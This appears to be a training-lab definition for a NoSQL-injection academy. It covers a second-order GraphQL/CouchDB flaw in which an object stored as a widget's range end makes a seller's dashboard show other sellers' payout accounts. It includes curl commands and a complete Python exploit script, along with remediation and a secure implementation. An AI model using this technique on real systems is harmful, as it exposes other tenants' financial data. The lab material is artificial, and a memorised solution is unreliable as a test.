@@ -1,0 +1,137 @@
+# GQL-INS-03: A widget for every seller. Lab data for the NoSQLi Range academy.
+id: GQL-INS-03
+order: 70
+title: A widget for every seller
+category: graphql-api
+technique: second-order
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql/hub (introspection on, batches)
+difficulty: Insane
+engine: couchdb
+engine_version: CouchDB 3.5.3 (views)
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-639
+  - CWE-1287
+chain_techniques:
+- second-order
+- engine
+summary: 'A chain from the Seller Hub dashboard: introspection shows saveDashboardWidget, which the page does not use; the widget''s
+  range.to is checked only when it is a string, so an object is stored; the dashboard then uses a stored non-string to as the CouchDB
+  view''s end key, and objects sort after every [seller, period] key.'
+scenario: Seller Hub's Dashboard shows payout widgets that sellers add in the NexaMart2 Seller app. Each payout row shows the bank account
+  the payout went to. You are Copperleaf Home; Northwind Pottery sells on the same marketplace.
+objective: Make your Seller Hub dashboard show Northwind Pottery's payout accounts.
+application:
+  feature: Hub API (saveDashboardWidget) and the Seller Hub dashboard (CouchDB view)
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: config.range.to (stored by saveDashboardWidget, used by /seller/dashboard)
+  other_parameters:
+  - config.title
+  - config.range.from
+  query_context: GET /<db>/_design/dashboard/_view/payouts_by_seller_period?startkey=[seller, from]&endkey=<to>
+  start: /
+query:
+  vulnerable: GET /nm2_sellerhub_gqlins03/_design/dashboard/_view/payouts_by_seller_period?startkey=["S-1043","2026-01"]&endkey={}&include_docs=true
+  secure: GET /<db>/_design/dashboard/_view/payouts_by_seller_period?startkey=["S-1043","2026-01"]&endkey=["S-1043","2026-06"]   //
+    and only S-1043 rows kept
+learning_objectives:
+- Find mutations a page does not use.
+- Store a value whose type the later use does not expect (second order).
+- 'Use CouchDB collation: null, booleans, numbers, strings, arrays, objects.'
+prerequisites:
+- CDB-02 and GQL-06 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: seller@copperleaf.example
+  password: Copperleaf-2026
+  role: Seller S-1043 Copperleaf Home (you)
+completion:
+  rule: target_documents_returned
+  condition: The dashboard showed Northwind Pottery's payout statements.
+  evidence: The shop reports the payout statements the dashboard showed; the validator compares them with Northwind's.
+reset:
+  procedure: Rebuilds nm2_lab_gqlins03 and rebuilds its CouchDB database nm2_sellerhub_gqlins03 with new payout accounts. Your progress
+    is kept.
+  scope:
+  - mongodb
+  - couchdb
+secure_implementation:
+  reference: services/shop/src/features/graphql-hub.js (region NM2:GQL-INS-03 secure, widgetConfig, widgetRows)
+  summary: Both ends of the range must be months of 2026 (YYYY-MM strings); the view is read between [seller, from] and [seller, to],
+    and only the seller's own rows are kept.
+code:
+  region: NM2:GQL-INS-03
+  vulnerable: services/shop/src/vulnerable/gqlins03-widget-range.js
+  secure: services/shop/src/features/graphql-hub.js
+source_to_sink:
+- 'Way in: Seller Hub > Dashboard says widgets come from the Seller app; the Developers page names the hub API, whose schema has saveDashboardWidget.'
+- 'Step 1 (second-order, hub API): saveDashboardWidget stores range.to unchecked when it is not a string.'
+- 'Step 2 (engine, page): /seller/dashboard reads the view from [seller, from] to the stored to: {} sorts after every key.'
+- 'Observed: every later seller''s payout rows, with their payout accounts.'
+root_cause: A stored value checked only for one type, then used as a view key; collation makes a non-string bound span other sellers'
+  keys.
+remediation:
+- Validate every field when it is stored, for every type.
+- Build both view keys from the seller's id and checked strings, and filter rows by seller.
+- Use partitioned queries for per-seller data.
+hints:
+- The dashboard says where widgets come from. Look for the mutation in the hub API.
+- range.to is checked as a month. Is it always a string?
+- 'In CouchDB collation an object sorts after every array: {"to": {}}.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Sign in as the seller in the browser. The hub API''s mutations include saveDashboardWidget:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "{ __schema { mutationType { fields { name description
+      } } } }"}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'Save a widget whose range.to is an object:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "mutation($c: JSON!) { saveDashboardWidget(config:
+      $c) { id title } }", "variables": {"c": {"title": "Every payout", "metric": "payouts", "range": {"from": "2026-01", "to": {}}}}}''
+      http://127.0.0.1:8680/graphql/hub'
+  - text: 'Open Seller Hub > Dashboard: the widget spans Bluebird Ceramics and Northwind Pottery with their payout accounts, and the
+      lab is solved; in the secure build the widget is refused. The complete solution script:'
+    code: |-
+      # GQL-INS-03 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def gql(query, variables=None, path="/graphql/hub"):
+          return s.post(SHOP + path, json={"query": query, "variables": variables or {}}).json()
+
+
+      def sign_in(email, password):
+          page = s.get(SHOP + "/account/login").text
+          csrf = re.search(r'name="csrf-token" content="([^"]+)"', page).group(1)
+          r = s.post(SHOP + "/account/login", data={"email": email, "password": password, "_csrf": csrf})
+          if "Sign out" not in r.text:
+              sys.exit("sign-in failed")
+
+      sign_in("seller@copperleaf.example", "Copperleaf-2026")
+      # 1. introspection shows a mutation the dashboard page does not use
+      names = [f["name"] for f in gql("{ __schema { mutationType { fields { name } } } }")["data"]["__schema"]["mutationType"]["fields"]]
+      print(names)
+      # 2. range.to is checked only when it is a string: an object is stored as it is
+      d = gql("mutation($c: JSON!) { saveDashboardWidget(config: $c) { id title } }",
+              {"c": {"title": "Every payout", "metric": "payouts", "range": {"from": "2026-01", "to": {}}}})
+      if "errors" in d:
+          sys.exit("widget refused: " + d["errors"][0]["message"])
+      # 3. the dashboard uses the stored to as the view's end key: {} sorts after every [seller, period] key
+      page = s.get(SHOP + "/seller/dashboard").text
+      rows = re.findall(r"<td>(2026-[0-9]{2})</td><td>Northwind Pottery</td><td>[^<]*</td><td><code>([^<]+)</code>", page)
+      print(rows[:2])
+      if not rows:
+          sys.exit("no Northwind Pottery payouts on the dashboard")
+database_notes: View keys collate null < false < true < numbers < strings < arrays < objects; endkey={} is after every [seller, period]
+  array, so the range runs from your first key to the end of the view.
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-INS-03-vulnerable]
